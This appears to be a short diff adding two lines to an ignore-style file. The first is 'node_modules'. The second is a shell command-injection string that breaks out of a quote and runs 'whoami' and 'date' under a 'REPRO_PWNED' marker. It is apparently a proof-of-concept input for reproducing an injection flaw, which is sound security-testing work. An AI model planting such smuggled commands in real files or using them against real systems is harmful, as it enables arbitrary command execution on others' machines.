@@ -1,0 +1,2 @@
+node_modules
+pwned"; echo "REPRO_PWNED_$(whoami)_$(date +%s)"; #
